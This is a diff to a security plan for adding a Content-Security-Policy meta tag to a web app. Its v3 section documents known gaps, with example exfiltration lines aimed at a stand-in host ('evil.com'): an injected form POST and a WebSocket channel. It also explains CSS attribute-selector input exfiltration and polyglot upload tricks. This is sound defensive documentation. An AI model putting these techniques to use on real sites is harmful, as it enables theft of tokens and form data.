@@ -37,7 +37,7 @@ Per directive, justification:
 
 ## Steps
 
-1. **Edit `frontend/index.html`** — add the meta tag inside `<head>`, before the existing `<link rel="preconnect">` lines (the meta should come early so the browser starts enforcing as soon as possible).
+1. **Edit `frontend/index.html`** — add the meta tag inside `<head>`, immediately after `<meta charset>` (the meta should come early so the browser starts enforcing as soon as possible). _v2 update: the `<link rel="preconnect">` lines mentioned in earlier revisions of this plan have been removed — they were violating `connect-src`. See "Removed in v2" below._
 
 2. **Restart Vite dev server** (`docker compose restart frontend`) so the page reloads with the new meta. Open DevTools → Console / Security tab.
 
@@ -49,7 +49,7 @@ Per directive, justification:
    - Pages public render (`/p/<tenant>/<workspace>/<locale>/pages/<slug>/`)
    - Services list + detail public render (the ld+json sink lives here — verify the SEO block still renders + the `<script type="ld+json">` doesn't trip script-src)
    - Bookings flow (public booking + admin appointments view)
-   - 2FA setup modal (TOTP QR is a data URI — verify it loads; covered by `img-src data:`)
+   - 2FA setup modal — `Setup2FAModal.tsx` uses `QRCodeSVG` from `qrcode.react`, which renders an inline `<svg>` element (NOT a `<img src="data:...">`); inline `<svg>` is part of the DOM and not subject to `img-src` at all. Verify the modal opens, the QR renders, scanning produces a working TOTP code in the authenticator app.
    - Hijack flow if accessible
 
 4. **Resolve any console CSP violations**:
@@ -82,9 +82,9 @@ None. No new packages.
 - **WebSocket scheme allowlist**: `ws: wss:` is wide. Acceptable trade-off for the stopgap given the only legitimate ws connection is dev HMR. Cloudflare task narrows to the exact hostname.
 - **CSP and the SPA shell only**: this meta only covers the SPA's `index.html`. Django admin pages (under `/admin/...`) serve their own HTML and don't pick up this meta. XSS in admin pages is a separate threat surface — addressed by the Cloudflare task setting the header globally.
 
-## Revisions after adversarial review (v1 + v2)
+## Revisions after adversarial review (v1 + v2 + v3)
 
-The as-shipped policy carries **7 directives**, not the 6 proposed above. Pass v1 added `base-uri` and `object-src`; pass v2 dropped the redundant `<link rel="preconnect">` fonts hints (they were emitting console violations against `connect-src`).
+The as-shipped policy carries **8 directives**, not the 6 proposed above. Pass v1 added `base-uri` and `object-src`; pass v2 dropped the redundant `<link rel="preconnect">` fonts hints (they were emitting console violations against `connect-src`). Pass v3 corrected an off-by-one in the directive count narration, mirrored `X-Frame-Options: DENY` into `preview.headers` (Vite's `server.headers` doesn't carry over to `pnpm preview`), and documented three pre-existing "active gap" classes the meta CAN'T close.
 
 Final policy in `frontend/index.html`:
 
@@ -113,6 +113,13 @@ Documentation changes in revisions:
 Removed in v2:
 
 - `<link rel="preconnect" href="https://fonts.googleapis.com">` and `<link rel="preconnect" href="https://fonts.gstatic.com">` — per CSP3 §6.7.4 these are matched against `connect-src`, which doesn't allowlist the font hosts. The stylesheet `<link rel="stylesheet">` two lines below still works (governed by `style-src`); we drop the preconnect tags rather than widening `connect-src` because the perf delta is marginal for Inter.
+
+Active gaps documented in v3 (NOT introduced by this PR — pre-existing classes the meta does not block, also tracked at the Cloudflare task and at the dedicated CSS-exfil ticket `86c9wth66`):
+
+- **CSS-based input exfil** — `style-src 'unsafe-inline'` permits injected `<style>` blocks; `img-src https:` permits their `background: url(...)` to beacon any host. A future HTML-injection sink can read `<input value="...">` char-by-char via CSS attribute selectors WITHOUT executing JS. Affects CSRF tokens in hidden inputs (HijackBanner has one), OTP codes mid-entry, invite tokens if ever rendered to inputs. NOT a fix in this PR — see ClickUp `86c9wth66` for the dedicated investigation. The meta gives a false sense of safety if read as "scripts blocked = safe": this entire CSS-only XSS sub-class still works.
+- **form-action exfil** — directive intentionally OMITTED so `HijackBanner.tsx`'s cross-origin POST to `${VITE_BACKEND_URL}/hijack/release/` keeps working (cross-origin in dev: localhost:8000 vs 5173). An injection sink can therefore plant `<form action="https://evil.com" method="POST">` and harvest form data on user submit. Cloudflare task lands the directive with the real prod hostname.
+- **`connect-src ws: wss:` ships in prod too** — the same `index.html` is the source of `vite build`'s output. A prod XSS could open `new WebSocket("wss://evil.com")` for C2 / streaming exfil. The Cloudflare task tightens to the prod API hostname; no app-level `new WebSocket` in `frontend/src/`, so the schemes can be dropped entirely once HMR is gone.
+- **`/media/` MIME enforcement is load-bearing for `script-src 'self'`** — if `/media/uploads/foo.js` were served with `Content-Type: application/javascript`, `<script src="/media/uploads/foo.js">` would pass `script-src 'self'`. Backend `CappedImageField` (`backend/api/fields.py`) extends `serializers.ImageField`, which routes uploads through Pillow's `Image.open()` — non-image uploads fail validation at the API boundary. BUT the prod static host serving `/media/` must still send `X-Content-Type-Options: nosniff` so browsers don't sniff polyglot uploads (image + JS) back into JS. Tracked in the Cloudflare task as part of the header bundle.
 
 Other findings deferred to the Cloudflare task `86c9vwgbh`:
 
